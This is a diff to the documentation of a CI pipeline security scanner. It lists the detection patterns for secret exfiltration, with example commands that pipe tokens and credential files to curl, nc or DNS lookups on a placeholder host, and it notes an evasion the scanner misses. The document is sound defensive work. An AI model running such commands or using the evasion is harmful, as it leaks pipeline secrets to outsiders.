@@ -577,7 +577,7 @@ not parsed`. What the patterns find is in `forbidden`:
 |---|---|---|
 | `secrets_dump` | critical | every secret at once: `${{ toJSON(secrets) }}` |
 | `dns_exfiltration` | critical | a secret in a DNS query name: `nslookup ${{ secrets.NPM_TOKEN }}.x.example`, `dig $API_TOKEN.x.example` |
-| `env_exfiltration`, `credential_exfiltration`, `pipe_to_shell`, `reverse_shell` | critical | as in a script: `env \| curl -d @-`, `cat ~/.npmrc \| curl -d @-`, `curl … \| sh` |
+| `env_exfiltration`, `credential_exfiltration`, `pipe_to_shell`, `reverse_shell` | critical | as in a script: `env \| curl -d @-`, `echo $NPM_TOKEN \| nc x.example 80`, `cat ~/.npmrc \| curl -d @-`, `curl … \| sh` |
 | `secret_to_log` | high | a secret encoded on its way to the log, past log masking: `echo ${{ secrets.NPM_TOKEN }} \| base64` |
 | `secret_to_network` | medium | a secret on a `curl` / `wget` command line: `curl -H "JOB-TOKEN: $CI_JOB_TOKEN" …` |
 
@@ -589,7 +589,8 @@ credentials. In a pipeline a token on a `curl` line is how a deploy logs in, so 
 is thrown away after the job), but `destructive_fs` is still named. The JavaScript words used for
 other unknown files (`process.exit`, `writeFile`, `yq eval`) are not checked there, only `eval(`.
 A secret encoded inside `$(…)` (a Basic auth header) or decoded (`base64 -d`) is not `secret_to_log`. Not seen: a secret handed to another action (`with: token: ${{ secrets.X }}`),
-what a called script or action does, and values that move between jobs or steps.
+what a called script or action does, a secret copied into a variable with an ordinary name
+(`T=${{ secrets.X }}` then `nslookup $T.x.example`), and values that move between jobs or steps.
 
 ## Limitations
 
